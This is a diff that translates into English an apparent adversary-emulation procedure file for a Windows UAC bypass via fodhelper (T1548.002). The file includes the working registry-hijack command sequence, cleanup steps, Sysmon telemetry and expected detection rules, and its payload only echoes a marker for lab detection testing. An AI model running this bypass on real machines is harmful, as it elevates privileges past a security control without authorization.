@@ -1,17 +1,17 @@
-# T1548.002 - Bypass de UAC via fodhelper
-# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
-# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+# T1548.002 - UAC bypass via fodhelper
+# Phase 2 procedure. Benign, in an authorized lab. The marker travels
+# on the command line (Sysmon EID 1) for level-1 correlation.
 id: proc-uac-fodhelper
 version: 1.0.0
 technique_id: T1548.002
 tactics: [privilege-escalation]
-name: 'Bypass de UAC via fodhelper'
-description: 'Bypass de UAC via fodhelper (emulacion benigna, marcador en la linea de comandos).'
+name: 'UAC bypass via fodhelper'
+description: 'UAC bypass via fodhelper (benign emulation, marker on the command line).'
 platform: windows
 executor: powershell
 risk: R3
-source: propio
-license: interno
+source: own
+license: internal
 command: |
   Write-Output "aidversary-run:{marker}"
   cmd /c reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /ve /d "cmd /c echo aidversary-run:{marker}" /f & reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /t REG_SZ /f & fodhelper.exe
@@ -20,11 +20,11 @@ cleanup: |
   cmd /c reg delete "HKCU\Software\Classes\ms-settings\Shell\Open\command" /f
 cleanup_verify: 'cmd /c reg query "HKCU\Software\Classes\ms-settings\Shell\Open\command"'
 requires:
-  - 'ejecucion(evildev, jdoe)'
+  - 'execution(evildev, jdoe)'
 provides:
-  - 'elevacion(evildev)'
+  - 'elevation(evildev)'
 telemetry:
-  - description: 'Creacion de proceso con el marcador: fodhelper'
+  - description: 'Process creation with the marker: fodhelper'
     logsource: sysmon
     event_id: 1
     indicators: ['{marker}', 'fodhelper']
@@ -33,4 +33,4 @@ telemetry:
 expected_detections:
   - rule_name: 'AIDV UAC Bypass fodhelper'
     technique_id: T1548.002
-    description: 'Deteccion de Bypass de UAC via fodhelper.'
+    description: 'Detection of UAC bypass via fodhelper.'
